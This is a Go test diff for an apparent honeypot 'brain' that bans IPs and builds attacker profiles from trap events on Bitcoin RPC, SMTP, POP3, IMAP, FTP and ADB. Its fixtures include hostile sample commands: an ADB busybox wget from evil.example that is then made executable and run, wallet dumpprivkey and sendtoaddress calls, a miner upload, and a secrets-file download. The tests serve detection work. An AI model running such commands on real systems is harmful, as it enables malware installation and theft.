@@ -94,6 +94,17 @@ func TestLureWriteBans(t *testing.T) {
 		{"pulsar", "upload", "PUT /admin/v2/functions/public/default/fn"},
 		{"pulsar", "delete", "/admin/v2/namespaces/public/default"},
 		{"pulsar", "write", "POST /admin/v2/clusters/x"},
+		{"btc", "heist", "sendtoaddress [bc1qthief9 4.7]"},
+		{"btc", "wallet", "dumpprivkey [bc1qmine]"},
+		{"smtp", "relay", "spammer@evil.example -> victim@other.example | 87 bytes | cheap pills"},
+		{"pop3", "dele", "1"},
+		{"imap", "append", "INBOX"},
+		{"ftp", "put", "miner.sh (410 bytes)"},
+		{"ftp", "del", "/www/index.html"},
+		{"ftp", "mkdir", "/www/shells"},
+		{"ftp", "get", "/backups/prod-secrets.json"},
+		{"adb", "exec", "cd /data/local/tmp && busybox wget http://evil.example/adb -O a"},
+		{"adb", "push", "/data/local/tmp/miner"},
 	}
 	for i, w := range writes {
 		b := testBrain(t)
@@ -119,6 +130,22 @@ func TestLureReadsDoNotBan(t *testing.T) {
 		{"pulsar", "probe", "/admin"},
 		{"pulsar", "list", "clusters "},
 		{"web", "health", "/healthz"},
+		{"btc", "probe", "GET /"},
+		{"btc", "rpc", "getbalance"},
+		{"btc", "unlock", "walletpassphrase [x]"},
+		{"smtp", "connect", ""},
+		{"smtp", "accept", "cron@backup-office.office.lan -> root@backup-office.office.lan | 42 bytes | report"},
+		{"smtp", "vrfy", "root"},
+		{"smtp", "login", "backup / hunter2 (try 1)"},
+		{"pop3", "connect", ""},
+		{"pop3", "login", "backup / hunter2 (try 1)"},
+		{"imap", "connect", ""},
+		{"imap", "login", "backup / hunter2 (try 1)"},
+		{"imap", "fetch", "1 (RFC822)"},
+		{"ftp", "connect", ""},
+		{"ftp", "login", "backup / hunter2 (try 1)"},
+		{"adb", "connect", "host::features=cmd"},
+		{"adb", "open", "tcp:5555"},
 	}
 	b := testBrain(t)
 	b.cfg.LureBan = true
@@ -134,6 +161,73 @@ func TestLureReadsDoNotBan(t *testing.T) {
 	}
 	if tw := b.wk.Traps["es"]; tw == nil || tw.Hits != 3 {
 		t.Fatalf("es hits not counted: %+v", tw)
+	}
+}
+
+// An SMTP relay attempt bans; the spammer's credentials land in the profile.
+func TestMailRelayBans(t *testing.T) {
+	b := testBrain(t)
+	b.cfg.LureBan = true
+	b.onLure(`{"t":"2026-12-09T10:00:00Z","trap":"smtp","ip":"3.4.5.6","action":"login","detail":"backup / hunter2 (try 1)"}`)
+	b.onLure(`{"t":"2026-12-09T10:00:00Z","trap":"smtp","ip":"3.4.5.6","action":"relay","detail":"spammer@evil.example -> victim@other.example | 87 bytes | cheap pills"}`)
+	waitFor(t, func() bool {
+		b.mu.Lock()
+		defer b.mu.Unlock()
+		return b.wk.Traps["smtp"] != nil && b.wk.Traps["smtp"].Bans == 1
+	})
+	b.mu.Lock()
+	defer b.mu.Unlock()
+	p := b.S.Profiles["3.4.5.6"]
+	if p == nil || !p.Tags["spammer"] || p.Logins != 1 {
+		t.Fatalf("profile %+v", p)
+	}
+	if len(p.Passwords) == 0 || p.Passwords[0] != "backup / hunter2" {
+		t.Fatalf("passwords %v", p.Passwords)
+	}
+}
+
+// An ADB shell command bans and its download URL lands in the profile IOCs.
+func TestADBExecIOC(t *testing.T) {
+	b := testBrain(t)
+	b.cfg.LureBan = true
+	b.onLure(`{"t":"2026-12-09T10:00:00Z","trap":"adb","ip":"3.4.5.8","action":"exec","detail":"cd /data/local/tmp && busybox wget http://evil.example/adb -O a && chmod +x a && ./a"}`)
+	waitFor(t, func() bool {
+		b.mu.Lock()
+		defer b.mu.Unlock()
+		return b.wk.Traps["adb"] != nil && b.wk.Traps["adb"].Bans == 1
+	})
+	b.mu.Lock()
+	defer b.mu.Unlock()
+	p := b.S.Profiles["3.4.5.8"]
+	if p == nil || !p.Tags["botnet"] {
+		t.Fatalf("profile %+v", p)
+	}
+	found := false
+	for _, h := range p.Hosts {
+		if h == "evil.example" {
+			found = true
+		}
+	}
+	if !found {
+		t.Fatalf("host IOC missing in %v", p.Hosts)
+	}
+}
+
+// An FTP upload bans and the dropped filename lands among the payload IOCs.
+func TestFTPPutPayload(t *testing.T) {
+	b := testBrain(t)
+	b.cfg.LureBan = true
+	b.onLure(`{"t":"2026-12-09T10:00:00Z","trap":"ftp","ip":"3.4.5.7","action":"put","detail":"miner.sh (410 bytes)"}`)
+	waitFor(t, func() bool {
+		b.mu.Lock()
+		defer b.mu.Unlock()
+		return b.wk.Traps["ftp"] != nil && b.wk.Traps["ftp"].Bans == 1
+	})
+	b.mu.Lock()
+	defer b.mu.Unlock()
+	p := b.S.Profiles["3.4.5.7"]
+	if p == nil || !p.Tags["dropper"] || len(p.Payloads) == 0 || p.Payloads[0] != "miner.sh" {
+		t.Fatalf("profile %+v", p)
 	}
 }
 
